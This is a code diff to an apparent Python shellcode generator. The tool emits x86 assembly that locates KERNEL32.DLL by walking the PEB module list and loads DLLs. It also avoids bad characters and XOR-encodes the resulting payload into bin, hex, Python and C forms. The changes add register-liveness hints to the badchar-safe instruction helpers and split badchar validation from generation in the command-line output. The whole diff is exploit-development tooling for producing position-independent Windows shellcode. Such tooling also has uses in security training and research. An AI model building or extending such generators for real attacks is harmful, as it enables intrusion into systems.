@@ -108,18 +108,28 @@ def _emit_framework_stubs_part1a(badchars: set[int], compact: bool = False) -> s
         lines.append("    mov eax, fs:[edx]")
     lines.extend(safe_mem_load("eax", "eax", 0x0c, badchars, tmp="edx"))
     lines.extend(safe_mem_load("eax", "eax", 0x1c, badchars, tmp="edx"))
-    lines.extend(safe_sub_imm("eax", 0x10, badchars, tmp="edx"))
+    # EAX holds the pointer being adjusted; result returned via RET. No register
+    # other than EAX is live here and the arithmetic flags are dead (RET next).
+    lines.extend(safe_sub_imm("eax", 0x10, badchars, live=frozenset(),
+                              flags_needed=frozenset(), tmp="edx"))
     lines.append("    ret")
     lines.append("")
 
     # find_kernel32_entry: walk InInitOrder looking for KERNEL32.DLL
     lines.append("find_kernel32_entry:")
     lines.extend(safe_mem_load("esi", "eax", 0x30, badchars, tmp="edx"))
-    lines.extend(safe_cmp_word("esi", 0, 0x004b, badchars, tmp="edx"))
+    # ESI (name ptr) is reused by the next two compares and EAX (module ptr) is
+    # used after the loop, so both are live. Each compare feeds a JNE, which
+    # consumes ZF only.
+    _cmp_live = frozenset({"eax", "esi"})
+    lines.extend(safe_cmp_word("esi", 0, 0x004b, badchars, live=_cmp_live,
+                               flags_needed=frozenset({"ZF"}), tmp="edx"))
     lines.append("    jne next")
-    lines.extend(safe_cmp_word("esi", 2, 0x0045, badchars, tmp="edx"))
+    lines.extend(safe_cmp_word("esi", 2, 0x0045, badchars, live=_cmp_live,
+                               flags_needed=frozenset({"ZF"}), tmp="edx"))
     lines.append("    jne next")
-    lines.extend(safe_cmp_word("esi", 12, 0x0033, badchars, tmp="edx"))
+    lines.extend(safe_cmp_word("esi", 12, 0x0033, badchars, live=_cmp_live,
+                               flags_needed=frozenset({"ZF"}), tmp="edx"))
     lines.append("    jne next")
     lines.extend(safe_mem_load("ebx", "eax", 0x18, badchars, tmp="edx"))
     lines.append("    ret")
@@ -128,7 +138,10 @@ def _emit_framework_stubs_part1a(badchars: set[int], compact: bool = False) -> s
     # next: advance to next module in list
     lines.append("next:")
     lines.extend(safe_mem_load("eax", "eax", 0x10, badchars, tmp="edx"))
-    lines.extend(safe_sub_imm("eax", 0x10, badchars, tmp="edx"))
+    # EAX holds the pointer being adjusted; control falls to JMP, so the
+    # arithmetic flags are dead and no other register is live.
+    lines.extend(safe_sub_imm("eax", 0x10, badchars, live=frozenset(),
+                              flags_needed=frozenset(), tmp="edx"))
     lines.append("    jmp find_kernel32_entry")
 
     return "\n".join(lines)
@@ -338,7 +351,10 @@ def _dll_load_block(dll: str, manifest: Manifest, layout: StackLayout) -> str:
         *safe_mem_store("ebp", module_off, "eax", bc),
         f"    ; {dll} base",
     ]
-    lines.extend(safe_add_imm("esp", cleanup, bc, tmp="ecx"))
+    # cdecl cleanup of the pushed DLL-name string. The module base is already
+    # stored; only EBP (the frame) must survive, and the flags are dead.
+    lines.extend(safe_add_imm("esp", cleanup, bc, live=frozenset({"ebp"}),
+                              flags_needed=frozenset(), tmp="ecx"))
     lines.append("    ; pop string from stack")
     lines.append("")
     return "\n".join(lines)
@@ -996,6 +1012,7 @@ def build(
     raw: bytes | None = None
     assembler: str | None = None
     asm_errors: list[str] = []
+    badchar_violations: list[tuple[int, int]] = []
     encoded_bytes: bytes | None = None
     encoder_report: str | None = None
 
@@ -1021,6 +1038,10 @@ def build(
             symbol_map_txt = smap.to_text()
         if raw:
             scan_result = scan(raw, manifest_badchars)
+            # Record raw-payload badchar violations separately from assembler
+            # errors so the CLI can report validation status distinctly from
+            # generation status.
+            badchar_violations = [(v.offset, v.value) for v in scan_result.violations]
             if not scan_result.clean:
                 if encode:
                     enc = xor_encode(raw, manifest_badchars)
@@ -1031,9 +1052,6 @@ def build(
                         asm_errors = (asm_errors or []) + [
                             f"[!] Encoding failed: {enc.diagnostics}"
                         ]
-                else:
-                    violations = _check_badchars(raw, manifest_badchars)
-                    asm_errors = (asm_errors or []) + violations
 
     contract_md = emit_full_contract_md(
         manifest, layout, template, config,
@@ -1078,6 +1096,7 @@ def build(
         checkpoints_json=checkpoints_json,
         assembler=assembler,
         asm_errors=asm_errors if asm_errors else None,
+        badchar_violations=badchar_violations if badchar_violations else None,
         nasm_listing=nasm_listing,
         symbol_map_json=symbol_map_json,
         symbol_map_txt=symbol_map_txt,
@@ -1231,6 +1250,8 @@ def main() -> None:
     )
     write_outputs(result, args.out)
 
+    # -- Generation: artifacts are written regardless of validation outcome.
+    print("[*] Generation:")
     print(f"[+] Generated: {args.out}/asm/generated.asm")
     print(f"[+] Debug:     {args.out}/asm/debug_runner.py")
     print(f"[+] Snippet:   {args.out}/asm/code_snippet.py")
@@ -1252,26 +1273,54 @@ def main() -> None:
             print(f"[+] Encoded:   {args.out}/bin/shellcode_encoded.{{bin,hex,py,c}}")
         if result.encoder_report:
             print(f"[+] Report:    {args.out}/Documentation/encoder_report.txt")
+    else:
+        # No bytes produced: this is a generation failure, not a validation one.
         if result.asm_errors:
+            print("[!] Generation: assembly FAILED", file=sys.stderr)
             for err in result.asm_errors:
                 print(f"    {err}", file=sys.stderr)
-            if not result.encoded_bytes:
-                sys.exit(1)
-    else:
-        if result.asm_errors:
-            print("[!] Assembly failed:")
-            for err in result.asm_errors:
-                print(f"    {err}")
             sys.exit(1)
-        elif not args.no_assemble:
-            print("[!] Assembly requested but no assembler available")
+        if not args.no_assemble:
+            print("[!] Generation: assembly requested but no assembler available",
+                  file=sys.stderr)
             sys.exit(1)
-        else:
-            print("[*] Assembly skipped (--no-assemble)")
-            if result.stack_layout_json:
-                print(f"[+] Stack:     {args.out}/asm/stack_layout.json")
-            if result.checkpoints_json:
-                print(f"[+] Evidence:  {args.out}/asm/checkpoints.json")
+        print("[*] Assembly skipped (--no-assemble)")
+        if result.stack_layout_json:
+            print(f"[+] Stack:     {args.out}/asm/stack_layout.json")
+        if result.checkpoints_json:
+            print(f"[+] Evidence:  {args.out}/asm/checkpoints.json")
+
+    # -- Validation: a distinct phase. Generation can succeed while the payload
+    # fails its badchar constraint; the two states are reported unambiguously.
+    print("[*] Validation:")
+    if result.shellcode_bytes is None:
+        print("    SKIPPED: no binary assembled, badchar constraint not verified")
+        print("    (generation succeeded; run with an assembler to validate)")
+        return
+    if result.asm_errors:
+        # e.g. XOR-encode requested but failed.
+        for err in result.asm_errors:
+            print(f"    {err}", file=sys.stderr)
+        sys.exit(1)
+    if result.encoded_bytes:
+        print(f"    PASS: raw payload carries badchars by design; delivered "
+              f"XOR-encoded ({len(result.encoded_bytes)} bytes), wrapper decodes "
+              f"at runtime")
+        return
+    if result.badchar_violations:
+        n = len(result.badchar_violations)
+        size = len(result.shellcode_bytes)
+        print(f"[!] FAILED: {n} badchar violation(s) in {size} assembled bytes",
+              file=sys.stderr)
+        for offset, value in result.badchar_violations[:16]:
+            ctx = result.shellcode_bytes[max(0, offset - 2):offset + 3].hex()
+            print(f"    0x{value:02x} at offset {offset} (context: {ctx})",
+                  file=sys.stderr)
+        if n > 16:
+            print(f"    ... and {n - 16} more", file=sys.stderr)
+        print("    Artifacts retained above for inspection.", file=sys.stderr)
+        sys.exit(2)
+    print(f"    PASS: 0 badchars in {len(result.shellcode_bytes)} assembled bytes")
 
 
 if __name__ == "__main__":
